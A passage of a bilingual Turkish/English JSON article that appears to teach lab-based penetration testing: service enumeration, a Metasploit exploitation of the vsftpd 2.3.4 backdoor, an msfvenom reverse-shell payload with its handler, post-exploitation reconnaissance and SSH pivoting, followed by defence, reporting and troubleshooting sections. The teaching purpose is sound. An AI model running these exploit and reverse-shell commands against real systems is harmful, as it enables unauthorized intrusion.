+              "tr": "Wireshark'ta bir TCP akışını izlemek için ilgili pakete sağ tıklayıp 'Follow → TCP Stream' seçin; HTTP Basic kimlik doğrulaması veya açık metin protokoller (FTP, Telnet, POP3) kullanılıyorsa kimlik bilgileri görülebilir. TLS trafiğinde içerik şifreli olduğu için yalnızca bağlantı kurulumu, SNI, sertifika bilgisi ve paket boyutları görünür. Ağır paket kayıpları veya yavaş çekimlerde istatistik menüsünden Conversations ve Service Response Time bölümlerini kullanın. Yakalama dosyalarını (pcap) paylaşmadan önce hassas bilgileri temizlemeyi unutmayın.",
+              "en": "To follow a TCP stream in Wireshark, right-click the packet and choose 'Follow → TCP Stream'; if HTTP Basic authentication or plaintext protocols (FTP, Telnet, POP3) are used, credentials may be readable. In TLS traffic the content is encrypted, so only the handshake, SNI, certificate information, and packet sizes are visible. For heavy packet loss or slow performance use the Conversations and Service Response Time statistics. Remember to sanitize capture files (pcap) before sharing them."
+            }
+          }
+        ]
+      },
+      {
+        "id": "enumeration-and-vuln-analysis",
+        "icon": "database",
+        "title": {
+          "tr": "Servis numaralandırma ve zafiyet analizi: NSE, WhatWeb, Nikto ve Searchsploit",
+          "en": "Service enumeration and vulnerability analysis: NSE, WhatWeb, Nikto, and Searchsploit"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Tarama açık portları gösterir; numaralandırma ise bu portların arkasındaki servisleri, sürümleri, yapılandırmaları ve olası zafiyetleri anlamaya çalışır. HTTP için sunucu başlıkları, teknoloji yığını, dizinler ve formlar; SMB için paylaşımlar ve sürüm bilgisi; DNS için zone transfer denemeleri ve alt alan adları; FTP/SSH için banner ve anonim erişim kontrolleri öne çıkar. Nmap NSE betikleri, WhatWeb, Nikto, gobuster/ffuf ve searchsploit laboratuvarda hızlıca sonuç verir; ancak her çıktı bir zafiyet kanıtı değildir, manuel doğrulama gerekir.",
+              "en": "Scanning reveals open ports; enumeration tries to understand the services, versions, configurations, and potential vulnerabilities behind them. For HTTP that means server headers, technology stack, directories, and forms; for SMB, shares and version information; for DNS, zone transfer attempts and subdomains; for FTP/SSH, banners and anonymous access checks. Nmap NSE scripts, WhatWeb, Nikto, gobuster/ffuf, and searchsploit give quick results in the lab, but not every output is proof of a vulnerability; manual verification is required."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Laboratuvarda servis numaralandırma",
+              "en": "Service enumeration in the lab"
+            },
+            "text": "# Install common enumeration tools on Kali if missing\nsudo apt update && sudo apt install -y whatweb nikto gobuster exploitdb\n\n# HTTP: technology fingerprint and common paths (lab target only)\nwhatweb -a 3 http://192.168.56.101/\nnikto -h http://192.168.56.101/ -o nikto.txt\ngobuster dir -u http://192.168.56.101/ -w /usr/share/wordlists/dirb/common.txt -t 20\n\n# SMB and DNS enumeration with NSE scripts\nsudo nmap -p 139,445 --script=smb-os-discovery,smb-enum-shares 192.168.56.101 -oA smb-enum\nsudo nmap -p 53 --script=dns-zone-transfer,dns-recursion 192.168.56.101 -oA dns-enum\n\n# Banner grabbing for FTP/SSH/SMTP with netcat\nnc -nv 192.168.56.101 21\nnc -nv 192.168.56.101 22\n\n# Map versions to public exploit references (read, do not run blindly)\nsearchsploit vsftpd 2.3.4\nsearchsploit --id openssh 7.2",
+            "note": {
+              "tr": "Gobuster için /usr/share/wordlists/dirb/common.txt yolu Kali'de bulunmayabilir; /usr/share/wordlists/dirb/common.txt veya /usr/share/seclists/Discovery/Web-Content/common.txt gibi mevcut bir listeyi kullanın. Nikto ve gobuster hedefe çok sayıda istek gönderir; yalnızca laboratuvarda veya onaylı testlerde çalıştırın.",
+              "en": "The path /usr/share/wordlists/dirb/common.txt may not exist on every Kali install; use an available list such as /usr/share/wordlists/dirb/common.txt or /usr/share/seclists/Discovery/Web-Content/common.txt. Nikto and gobuster send many requests; run them only in the lab or in authorized tests."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Searchsploit sonuçları sürüm eşleşmesine dayanır ve yanlış pozitif olabilir; bir zafiyeti doğrulamadan önce servis sürümünü, yapılandırmayı ve hedefin gerçekten o sürümü çalıştırıp çalıştırdığını doğrulayın. Otomatik zafiyet tarayıcıları (Nessus, OpenVAS/Greenbone) rapor üretmeyi hızlandırır ama ağı gürültüye boğar ve yanlış bulgular üretebilir. Bir bulguyu rapora yazmadan önce yeniden üretin, etkisini anlayın ve düzeltme önerisini ekleyin. CVSS puanı riskin ciddiyetini göstermeye yardımcı olur ama işletme bağlamı olmadan tek başına karar vermek için yeterli değildir.",
+              "en": "Searchsploit results rely on version matching and can be false positives; before confirming a vulnerability verify the service version, configuration, and that the target actually runs that version. Automated vulnerability scanners (Nessus, OpenVAS/Greenbone) speed up reporting but flood the network with noise and can produce false findings. Before writing a finding into a report, reproduce it, understand its impact, and add a remediation recommendation. A CVSS score helps show severity but is not enough for a decision without business context."
+            }
+          }
+        ]
+      },
+      {
+        "id": "exploitation-basics",
+        "icon": "bug",
+        "title": {
+          "tr": "Sömürü temelleri: Metasploit, yükler ve kontrollü doğrulama",
+          "en": "Exploitation basics: Metasploit, payloads, and controlled verification"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sömürü aşaması, bulunan bir zafiyetin gerçekten kullanılabilir olduğunu kanıtlamak için kontrollü bir deneme yapmaktır. Metasploit Framework, modülleri (exploit, auxiliary, payload, encoder, post) aynı arayüzde toplar; msfconsole içinde arama yapabilir, modül seçebilir, seçenekleri görebilir ve hedefe göre yapılandırabilirsiniz. Sömürü öncesi hedefin anlık görüntüsünü aldığınızdan ve modülün hangi sürümü hedeflediğini belgelediğinizden emin olun. Laboratuvarda Metasploitable2/3 gibi kasıtlı hedefler üzerinde deneme yapın; gerçek sistemlerde sömürü öncesi yazılı izin ve geri alma planı şarttır.",
+              "en": "Exploitation is the controlled attempt to prove that a discovered vulnerability is actually usable. The Metasploit Framework brings modules (exploit, auxiliary, payload, encoder, post) under one interface; inside msfconsole you can search, select a module, view options, and configure it for the target. Before exploitation make sure you have a snapshot of the target and document which version the module targets. Practise on intentionally vulnerable targets such as Metasploitable2/3 in the lab; on real systems exploitation requires written permission and a rollback plan."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Metasploit temel akışı (yalnızca laboratuvar hedefi)",
+              "en": "Basic Metasploit workflow (lab target only)"
+            },
+            "text": "# Start the service and console (Kali)\nsudo systemctl start postgresql 2>/dev/null || true\nsudo msfdb init 2>/dev/null || true\nmsfconsole -q\n\n# Inside msfconsole (example lab target: 192.168.56.101, Metasploitable)\n# 1) Search and inspect a module\nsearch type:auxiliary smb_version\nuse auxiliary/scanner/smb/smb_version\nshow options\nset RHOSTS 192.168.56.101\nrun\n\n# 2) A classic Metasploitable2 service (vsftpd 2.3.4 backdoor) - lab only\nsearch vsftpd 2.3.4\nuse exploit/unix/ftp/vsftpd_234_backdoor\nshow options\nset RHOSTS 192.168.56.101\ncheck\nexploit\n\n# 3) Manage sessions\nsessions -l\nsessions -i 1\n# Inside the session: id, uname -a, whoami, then exit\n\n# 4) Generate a simple payload for a lab listener (msfvenom example)\n# msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.56.102 LPORT=4444 -f elf -o lab-shell.elf\n# Start the handler: use exploit/multi/handler; set PAYLOAD linux/x64/shell_reverse_tcp; set LHOST 192.168.56.102; exploit",
+            "note": {
+              "tr": "Metasploitable2'deki vsftpd 2.3.4 arka kapısı yalnızca laboratuvar örneğidir ve güncel sistemlerde bu sürüm bulunmaz. 'check' komutu her modülde desteklenmez; desteklenmiyorsa sömürünün hedef sürümle eşleştiğini belgeleyin. Gerçek hedeflerde oturum açmadan önce müşteri onayı olmadan kalıcılık, kullanıcı oluşturma veya veri değiştirme yapmayın.",
+              "en": "The vsftpd 2.3.4 backdoor on Metasploitable2 is only a lab example and that version is not found on current systems. 'check' is not supported by every module; if it is not supported, document that the exploit matches the target version. On real targets do not create persistence, users, or modify data without client approval before opening a session."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Web uygulaması sömürüsü ayrı bir uzmanlık alanıdır; laboratuvarda OWASP Juice Shop veya DVWA üzerinde SQL enjeksiyonu, XSS, yetkilendirme hataları ve yükleme zafiyetlerini deneyebilirsiniz. Parola deneme saldırıları (Hydra gibi) yalnızca kapsamda açıkça izin verilmişse ve hesap kilitleme politikası göz önünde bulundurularak düşük hızda yapılmalıdır; aksi hâlde hesaplar kilitlenir ve hizmet kesintisi yaşanır. Sömürü sırasında her adımı (komut, zaman, çıktı, ekran görüntüsü) not etmek raporlamayı ve tekrar üretilebilirliği sağlar.",
+              "en": "Web application exploitation is a separate specialty; in the lab you can try SQL injection, XSS, authorization flaws, and upload vulnerabilities on OWASP Juice Shop or DVWA. Password guessing attacks (such as Hydra) must be done only when explicitly in scope and at a slow rate that considers account lockout policies; otherwise accounts lock and service is disrupted. Record every step during exploitation (command, time, output, screenshot) to support reporting and reproducibility."
+            }
+          }
+        ]
+      },
+      {
+        "id": "post-exploitation",
+        "icon": "key",
+        "title": {
+          "tr": "Sömürü sonrası: yetki yükseltme, yanal hareket ve temizlik",
+          "en": "Post-exploitation: privilege escalation, lateral movement, and cleanup"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sömürü sonrası aşamanın amacı, elde edilen erişimin sınırlarını ve etkisini anlamaktır: hangi kullanıcıyla oturum açtınız, hangi dosyaları okuyabiliyorsunuz, başka hangi sistemlere erişim var? Laboratuvarda 'sudo -l', SUID bitli dosyalar, cron görevleri, yazma izinli yapılandırma dosyaları ve ortam değişkenleri gibi klasik yetki yükseltme kontrollerini deneyin. LinPEAS gibi betikler ipuçlarını hızlıca toplar ama her bulgu doğrulanmalıdır. Yanal hareket için SSH tünelleri, proxychains veya port yönlendirme kavramlarını laboratuvarda öğrenin; gerçek testlerde kapsam dışı sistemlere dokunmak testi iptal ettirebilir.",
+              "en": "The goal of post-exploitation is to understand the limits and impact of the access obtained: which user did you log in as, which files can you read, what other systems are reachable? In the lab try classic privilege-escalation checks such as 'sudo -l', SUID binaries, cron jobs, world-writable configuration files, and environment variables. Scripts such as LinPEAS quickly collect hints but every finding must be verified. Learn lateral movement concepts such as SSH tunnels, proxychains, and port forwarding in the lab; touching out-of-scope systems during a real test can cancel the engagement."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Sömürü sonrası temel keşif (yalnızca laboratuvar)",
+              "en": "Basic post-exploitation discovery (lab only)"
+            },
+            "text": "# Current identity, groups, kernel, and system information\nid\nwhoami\nhostname\nuname -a\ncat /etc/os-release 2>/dev/null | head -5\n\n# What can this user run with sudo? (no password prompts if NOPASSWD is set)\nsudo -l 2>/dev/null || true\n\n# SUID/SGID binaries and cron jobs - common privilege escalation surfaces\nfind / -perm -4000 -type f 2>/dev/null | head -40\nls -la /etc/cron* 2>/dev/null | head -40\n\n# Network view from inside the compromised lab host\nip -br a\nss -tulpn 2>/dev/null | head -30\ncat /etc/hosts\n\n# Pivot example: local port forward through an SSH session (lab only)\n# ssh -N -L 8080:127.0.0.1:80 user@192.168.56.101\n# Then browse http://127.0.0.1:8080 on the attacker machine",
+            "note": {
+              "tr": "Bu komutlar gerçek bir sistemde çalıştırıldığında dosya içerikleri, ortam değişkenleri ve ağ yapılandırmaları hassas bilgi içerebilir. Kanıt toplarken yalnızca gerekli çıktıyı alın, kişisel verileri maskeleyin ve test sonunda oluşturduğunuz tüm dosyaları/hesapları listeleyip temizleyin.",
+              "en": "When these commands run on a real system, file contents, environment variables, and network configurations can contain sensitive information. Collect only the output you need, mask personal data, and at the end of the test list and clean up every file/account you created."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Temizlik ve durum tespiti sömürü sonrasının ayrılmaz parçasıdır: yüklediğiniz dosyaları, oluşturduğunuz kullanıcıları, eklediğiniz cron görevlerini ve değiştirdiğiniz yapılandırmaları not edin; test bitiminde hepsini geri alın. Kalıcılık (persistence) mekanizmalarını yalnızca açıkça istenmişse ve geri alma yöntemiyle birlikte kurun. Rapor için her oturumun zaman çizelgesini, kullanılan komutları ve elde edilen kanıtları düzenli bir klasörde toplayın; bu kayıtlar hem raporun hem de olası bir itirazın temelini oluşturur.",
+              "en": "Cleanup and keeping track are an inseparable part of post-exploitation: note files you uploaded, users you created, cron jobs you added, and configurations you changed; revert all of them at the end of the test. Install persistence mechanisms only when explicitly requested and only together with the removal method. For the report, collect each session's timeline, commands used, and evidence in an organized folder; these records are the basis of both the report and any dispute."
+            }
+          }
+        ]
+      },
+      {
+        "id": "defense-and-hardening",
+        "icon": "shield-check",
+        "title": {
+          "tr": "Savunan taraf: aynı araçları saldırıyı tespit etmek ve kapatmak için kullanmak",
+          "en": "The defender's side: using the same tools to detect and close attacks"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sızma testi öğrenmenin en değerli tarafı, saldırının nasıl göründüğünü bilerek savunmayı güçlendirmektir. Bir kurumda temel savunma katmanları şunlardır: güncel varlık envanteri, düzenli yama yönetimi, ağ bölümleme (VLAN/segment), giden ve gelen trafik için varsayılan red güvenlik duvarı, çok faktörlü kimlik doğrulama, en az yetki ilkesi, merkezi günlük toplama ve yedekleme. Açık kaynak tarafta Suricata veya Zeek ile ağ izleme, Wazuh/ELK gibi araçlarla günlük analizi, CrowdSec/fail2ban ile otomatik engelleme ve düzenli yedekleme tatbikatları öne çıkar.",
+              "en": "The most valuable part of learning penetration testing is strengthening defence by knowing what an attack looks like. Core defence layers in an organization are: an up-to-date asset inventory, regular patch management, network segmentation (VLAN/segment), a default-deny firewall for inbound and outbound traffic, multi-factor authentication, least privilege, centralized log collection, and backups. On the open-source side, network monitoring with Suricata or Zeek, log analysis with tools such as Wazuh/ELK, automated blocking with CrowdSec/fail2ban, and regular backup drills stand out."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Saldırı / Test tekniği",
+                "Savunma karşılığı",
+                "Tespit izi"
+              ],
+              "en": [
+                "Attack / test technique",
+                "Defensive control",
+                "Detection trace"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Nmap port taraması",
+                  "Gereksiz servisleri kapatın, gelen bağlantıları sınırlayın, IDS kullanın.",
+                  "Kısa sürede çok sayıda SYN/bağlantı denemesi, firewall/IDS logları."
+                ],
+                [
+                  "Wireshark ile dinleme",
+                  "Anahtarlamalı ağ, VLAN segmentasyonu, 802.1X, şifreli protokoller.",
+                  "Port mirroring/SPAN yanlış yapılandırması, ARP tablosu değişimleri."
+                ],
+                [
+                  "Zayıf parola denemesi",
+                  "MFA, parola politikası, hesap kilitleme, hız sınırlama.",
+                  "Başarısız oturum açma artışı, aynı IP'den çok sayıda deneme."
+                ],
+                [
+                  "Bilinen servis zafiyeti (vsftpd, SMB vb.)",
+                  "Yama yönetimi, gereksiz servisleri kaldırma, imza tabanlı tespit.",
+                  "Şüpheli komut yürütme, beklenmeyen dış bağlantılar."
+                ],
+                [
+                  "Web zafiyeti (SQLi/XSS)",
+                  "Girdi doğrulama, WAF, güvenli kodlama, en az yetki veritabanı hesabı.",
+                  "WAF alarmları, anormal HTTP parametreleri, hata sayfaları."
+                ],
+                [
+                  "Yanal hareket",
+                  "Bölümleme, sunucular arası erişim matrisi, ayrıcalıklı erişim yönetimi.",
+                  "Normal dışı SMB/SSH/RDP bağlantıları, yeni hesap oluşturma."
+                ]
+              ],
+              "en": [
+                [
+                  "Nmap port scan",
+                  "Close unnecessary services, limit inbound connections, use IDS.",
+                  "Many SYN/connection attempts in a short time, firewall/IDS logs."
+                ],
+                [
+                  "Sniffing with Wireshark",
+                  "Switched network, VLAN segmentation, 802.1X, encrypted protocols.",
+                  "Misconfigured port mirroring/SPAN, ARP table changes."
+                ],
+                [
+                  "Weak password guessing",
+                  "MFA, password policy, account lockout, rate limiting.",
+                  "Spike in failed logins, many attempts from one IP."
+                ],
+                [
+                  "Known service vulnerability (vsftpd, SMB, etc.)",
+                  "Patch management, remove unnecessary services, signature-based detection.",
+                  "Suspicious command execution, unexpected outbound connections."
+                ],
+                [
+                  "Web vulnerability (SQLi/XSS)",
+                  "Input validation, WAF, secure coding, least-privilege database account.",
+                  "WAF alerts, abnormal HTTP parameters, error pages."
+                ],
+                [
+                  "Lateral movement",
+                  "Segmentation, server-to-server access matrix, privileged access management.",
+                  "Unusual SMB/SSH/RDP connections, new account creation."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Kendi laboratuvarınızda kırmızı takım (saldırgan) ve mavi takım (savunmacı) alıştırmaları yapın: Nmap taramasını Suricata ile yakalamayı, başarısız SSH denemelerini fail2ban ile engellemeyi ve değişiklikleri merkezi günlükte görmeyi deneyin. Savunmada 'savunma derinliği' ilkesi geçerlidir: tek bir kontrol (örneğin güvenlik duvarı) yeterli değildir; yama, kimlik doğrulama, segmentasyon, izleme ve yedekleme birlikte çalışmalıdır. Güvenlik duvarı kurallarınızı sitedeki Linux güvenlik duvarı rehberiyle birlikte gözden geçirin.",
+              "en": "Run red-team (attacker) and blue-team (defender) exercises in your own lab: try detecting an Nmap scan with Suricata, blocking failed SSH attempts with fail2ban, and seeing changes in centralized logs. 'Defence in depth' applies: a single control (such as a firewall) is not enough; patching, authentication, segmentation, monitoring, and backups must work together. Review your firewall rules together with the site's Linux firewall guide."
+            }
+          }
+        ]
+      },
+      {
+        "id": "reporting-and-career",
+        "icon": "file-text",
+        "title": {
+          "tr": "Raporlama ve profesyonellik: bulguları düzeltmeye dönüştürmek",
+          "en": "Reporting and professionalism: turning findings into fixes"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "İyi bir sızma testi raporu, teknik detayların yanında karar vericilerin anlayacağı bir yönetici özeti içerir. Yaygın yapı şöyledir: kapsam ve test penceresi, kullanılan yöntemler, risk özeti, bulgular (başlık, önem derecesi/CVSS, etkilenen varlık, kanıt adımları, etki, düzeltme önerisi) ve ekler (çıktılar, ekran görüntüleri, araç sürümleri). Her bulgu tekrar üretilebilir olmalıdır; 'zafiyet var' demek yetmez, hangi komut veya istekle görüldüğünü yazmak gerekir. Yönetici özetinde teknik jargonu azaltın, iş etkisini ve öncelik sırasını netleştirin.",
+              "en": "A good penetration test report contains an executive summary that decision-makers understand alongside technical detail. A common structure is: scope and test window, methods used, risk summary, findings (title, severity/CVSS, affected asset, reproduction steps, impact, remediation advice), and appendices (outputs, screenshots, tool versions). Every finding must be reproducible; saying 'there is a vulnerability' is not enough, you must write which command or request exposed it. Keep jargon low in the executive summary and make business impact and priority order clear."
+            }
+          },
+          {
+            "type": "checklist",
+            "items": [
+              {
+                "tr": "Kapsam, zaman penceresi ve yazılı izin rapora eklendi.",
+                "en": "Scope, time window, and written authorization are included in the report."
+              },
+              {
+                "tr": "Her bulgu için etkilenen varlık, önem derecesi, kanıt ve düzeltme önerisi yazıldı.",
+                "en": "For every finding, affected asset, severity, evidence, and remediation advice are written."
+              },
+              {
+                "tr": "Bulgular manuel olarak doğrulandı; yanlış pozitifler ayıklandı.",
+                "en": "Findings were manually verified; false positives were removed."
+              },
+              {
+                "tr": "Test sırasında oluşturulan dosya, hesap ve yapılandırma değişiklikleri listelenip temizlendi.",
+                "en": "Files, accounts, and configuration changes created during the test were listed and cleaned up."
+              },
+              {
+                "tr": "Hassas veriler maskelendi; kanıtlar şifreli ve erişimi sınırlı bir yerde saklandı.",
+                "en": "Sensitive data was masked; evidence is stored encrypted and access-controlled."
+              },
+              {
+                "tr": "Yeniden test (retest) ve sorumlu açıklama planı müşteriyle paylaşıldı.",
+                "en": "The retest and responsible disclosure plan were shared with the client."
+              }
+            ]
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Kariyer ve öğrenme yolu için laboratuvarınızda düzenli pratik yapın: TryHackMe ve HackTheBox gibi platformlar rehberli odalar sunar, VulnHub hazır kırılgan imajlar sağlar, OWASP Juice Shop ve DVWA web zafiyetlerini öğretir. Kendi ağınızda yaptığınız denemeleri not edin, her tekniği yasal sınırlar içinde tekrar edin ve öğrendiklerinizi savunma tarafına (yama, izleme, segmentasyon) uygulayın. Sızma testi tek seferlik bir araç kullanımı değil, sürekli öğrenme, etik sorumluluk ve net raporlama disiplinidir.",
+              "en": "For career and learning, practise regularly in your lab: platforms such as TryHackMe and HackTheBox offer guided rooms, VulnHub provides ready vulnerable images, and OWASP Juice Shop and DVWA teach web vulnerabilities. Document your experiments in your own network, repeat each technique within legal boundaries, and apply what you learn to defence (patching, monitoring, segmentation). Penetration testing is not one-off tool usage but continuous learning, ethical responsibility, and clear reporting discipline."
+            }
+          }
+        ]
+      },
+      {
+        "id": "lab-troubleshooting",
+        "icon": "bug",
+        "title": {
+          "tr": "Laboratuvar sorun giderme: bağlantı yok, tarama boş, paket yakalanmıyor",
+          "en": "Lab troubleshooting: no connectivity, empty scans, no packets captured"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Laboratuvarda en sık karşılaşılan sorunlar ağ modu, güvenlik duvarı ve araç yetkileriyle ilgilidir. Aşağıdaki tablo belirtileri ve ilk kontrolleri özetler. Sanal makine ağ modunu (NAT, host-only, bridged) yanlışlıkla değiştirmek hedeflerin görünmemesine veya gerçek ağa sızmasına yol açabilir; her denemeden önce 'ip route' ve 'ping' ile ağın beklediğiniz gibi olduğunu doğrulayın.",
+              "en": "The most common lab issues involve network mode, firewall, and tool privileges. The table below summarizes symptoms and first checks. Accidentally changing a VM's network mode (NAT, host-only, bridged) can make targets invisible or leak traffic onto your real network; before each exercise verify the network with 'ip route' and 'ping'."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Belirti",
+                "Olası neden",
+                "İlk çözüm"
+              ],
+              "en": [
+                "Symptom",
+                "Likely cause",
+                "First fix"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "Kali hedefe ping atamıyor",
+                  "VM'ler farklı ağ modunda veya hedef kapalı.",
+                  "Her iki VM'nin ağ modunu kontrol edin, ip -br a ile aynı alt ağda mı bakın, hedefi açın."
+                ],
+                [
+                  "nmap -sn hiç host bulmuyor",
+                  "ICMP engelli veya hedef farklı ağda.",
+                  "-PS/-PA/-PE seçeneklerini deneyin, ip route ve arp tablosunu kontrol edin."
+                ],
+                [
+                  "Nmap 'filtered' dolu",
+                  "Hedef güvenlik duvarı veya ana makine güvenlik duvarı engelliyor.",
+                  "Hedef VM güvenlik duvarını laboratuvar için geçici kapatın, kaynak/destek kurallarını kontrol edin."
+                ],
+                [
+                  "Wireshark arayüzü boş",
+                  "Yanlış arayüz seçilmiş veya yetki yok.",
+                  "Kali'de ip -br addr ile doğru arayüzü seçin; wireshark grubu/capability izinlerini kontrol edin."
+                ],
+                [
+                  "Metasploit modülü başlamıyor",
+                  "Veritabanı servisi kapalı veya RHOSTS boş.",
+                  "sudo systemctl start postgresql; msfdb init; show options ile zorunlu alanları doldurun."
+                ],
+                [
+                  "Sanal makine çok yavaş",
+                  "Ana makinede bellek/CPU yetersiz veya anlık görüntü çok eski.",
+                  "VM başına kaynak ayırın; gereksiz snapshot'ları temizleyin, ana makineyi kapatıp kaynak açın."
+                ],
+                [
+                  "Oturumlar karışıyor",
+                  "Aynı anda çok sayıda oturum veya yanlış hedef.",
+                  "sessions -l ile oturumları listeleyin; her denemeden önce snapshot'a geri dönün."
+                ]
+              ],
+              "en": [
+                [
+                  "Kali cannot ping the target",
+                  "VMs on different network modes or target offline.",
+                  "Check both VMs' network mode, see if they share a subnet with ip -br a, power on the target."
+                ],
+                [
+                  "nmap -sn finds no hosts",
+                  "ICMP blocked or target on another network.",
+                  "Try -PS/-PA/-PE, check ip route and the ARP table."
+                ],
+                [
+                  "Nmap shows many 'filtered'",
+                  "Target or host firewall blocking.",
+                  "Temporarily disable the target VM firewall for the lab, check source/destination rules."
+                ],
+                [
+                  "Wireshark interface is empty",
+                  "Wrong interface selected or no permission.",
+                  "Select the right interface with ip -br addr on Kali; check wireshark group/capability permissions."
+                ],
+                [
+                  "Metasploit module will not start",
+                  "Database service stopped or RHOSTS empty.",
+                  "sudo systemctl start postgresql; msfdb init; fill required fields shown by show options."
+                ],
+                [
+                  "VM is very slow",
+                  "Host out of memory/CPU or very old snapshot.",
+                  "Allocate resources per VM; clean old snapshots, close host apps to free resources."
+                ],
+                [
+                  "Sessions are mixed up",
+                  "Too many concurrent sessions or wrong target.",
+                  "List sessions with sessions -l; revert to a snapshot before each exercise."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Laboratuvar teşhis komutları",
+              "en": "Lab diagnostic commands"
+            },
+            "text": "# Network and route checks on both VMs\nip -br addr\nip route\nping -c 2 192.168.56.1\narp -an\n\n# Who is listening on the target, and is the port reachable?\nss -tulpn\nnc -zv 192.168.56.101 21 22 80 443 445\n\n# Capture on the lab interface and test with a known request\nsudo tcpdump -i any -nn -c 10 host 192.168.56.101\ncurl -s -m 5 http://192.168.56.101/ >/dev/null && echo \"HTTP reachable\"\n\n# Check service status in Kali (Metasploit DB, Kali services)\nsystemctl status postgresql --no-pager 2>/dev/null | head -12\nsudo msfdb status 2>/dev/null | head -20",
+            "note": {
+              "tr": "Kali'nin 2025/2026 sürümlerinde bazı servisler varsayılan olarak kapalı gelebilir; msfdb init komutu veritabanını başlatır. Laboratuvar dışında bu komutları çalıştırırken hedefin adresini değiştirmeyi unutmayın.",
+              "en": "Some services may be disabled by default in Kali 2025/2026; msfdb init starts the database. When running these commands outside the lab, do not forget to change the target address."
+            }
+          }
+        ]
+      },
+      {
+        "id": "checklist-and-next-steps",
+        "icon": "check",
+        "title": {
+          "tr": "Kontrol listesi ve sonraki adımlar",
+          "en": "Checklist and next steps"
+        },
+        "blocks": [
+          {
+            "type": "checklist",
+            "items": [
+              {
+                "tr": "Testin yazılı izni, kapsamı, zaman penceresi ve yasakları netleştirildi.",
+                "en": "Written authorization, scope, time window, and prohibitions for the test are clear."
+              },
+              {
+                "tr": "Laboratuvar tamamen izole; sanal makinelerin ağ modu, anlık görüntüleri ve kaynakları doğrulandı.",
+                "en": "The lab is fully isolated; VM network modes, snapshots, and resources are verified."
+              },
+              {
+                "tr": "Kali ve hedef sistemler güncel; Metasploit veritabanı ve gerekli araçlar çalışıyor.",
+                "en": "Kali and target systems are updated; the Metasploit database and required tools work."
+              },
+              {
+                "tr": "Keşif ve tarama çıktıları (-oA) düzenli bir klasöre kaydedildi; yalnızca laboratuvar hedeflerine tarama yapıldı.",
+                "en": "Discovery and scan outputs (-oA) are saved in an organized folder; only lab targets were scanned."
+              },
+              {
+                "tr": "Wireshark/tcpdump yakalamaları yalnızca izinli arayüzde alındı ve hassas veriler temizlendi.",
+                "en": "Wireshark/tcpdump captures were taken only on authorized interfaces and sensitive data was sanitised."
+              },
+              {
+                "tr": "Sömürü adımları öncesi hedefin anlık görüntüsü vardı; yapılan tüm değişiklikler not edildi.",
+                "en": "A target snapshot existed before exploitation steps; all changes made were recorded."
+              },
+              {
+                "tr": "Rapor yönetici özeti, bulgular, kanıt, CVSS/risk ve düzeltme önerilerini içeriyor.",
+                "en": "The report includes an executive summary, findings, evidence, CVSS/risk, and remediation advice."
+              },
+              {
+                "tr": "Test sonrası dosyalar, hesaplar ve yapılandırma değişiklikleri temizlendi; tekrar test planlandı.",
+                "en": "Files, accounts, and configuration changes were cleaned up after the test; a retest is planned."
+              }
+            ]
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Bu rehberdeki teknikleri pekiştirmek için laboratuvarınızda Nmap, Wireshark ve Metasploit akışını birkaç kez tekrar edin; her seferinde hedefin anlık görüntüsüne dönün ve farklı servisleri inceleyin. Ağ güvenliği ve sızma testi birbirini tamamlayan savunma ve saldırı bakış açılarını gerektirir. Güvenlik duvarı, yedekleme ve gizlilik rehberleriyle birlikte çalışarak öğrendiklerinizi gerçek yaşamda güvenli biçimde uygulayabilirsiniz.",
+              "en": "To consolidate the techniques in this guide, repeat the Nmap, Wireshark, and Metasploit workflow in your lab several times; revert to the target snapshot each time and examine different services. Network security and penetration testing require complementary attacker and defender perspectives. Work through the firewall, backup, and privacy guides to apply what you learn safely in real life."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "/articles/linux-firewall-and-networking-basics/",
+                "external": false,
+                "label": "Linux Güvenlik Duvarı ve Ağ Temelleri",
+                "text": {
+                  "tr": "Savunma tarafında nftables/UFW kurallarını ve ağ teşhisini derinleştirin.",
+                  "en": "Deepen your nftables/UFW rules and network diagnostics on the defensive side."
+                }
+              },
+              {
+                "href": "/articles/virtual-machines-kvm-qemu-gpu-passthrough/",
+                "external": false,
+                "label": "KVM/QEMU ile Sanal Makineler",
+                "text": {
+                  "tr": "İzole laboratuvarınızı KVM/QEMU ile kurmayı öğrenin.",
+                  "en": "Learn to build your isolated lab with KVM/QEMU."
+                }
+              },
+              {
+                "href": "/articles/privacy-and-security-guide/",
+                "external": false,
+                "label": "Gizlilik ve Güvenlik Rehberi",
+                "text": {
+                  "tr": "Saldırı yüzeyinizi azaltmak için kişisel güvenlik ilkelerini gözden geçirin.",
+                  "en": "Review personal security principles to reduce your attack surface."
+                }
+              }
+            ],
+            "title": {
+              "tr": "İlgili rehberler",
+              "en": "Related guides"
+            }
+          }
+        ]
+      },
+      {
+        "id": "video-resources",
+        "icon": "clapperboard",
+        "title": {
+          "tr": "Video kaynakları ve resmî belgeler",
+          "en": "Video sources and official documentation"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
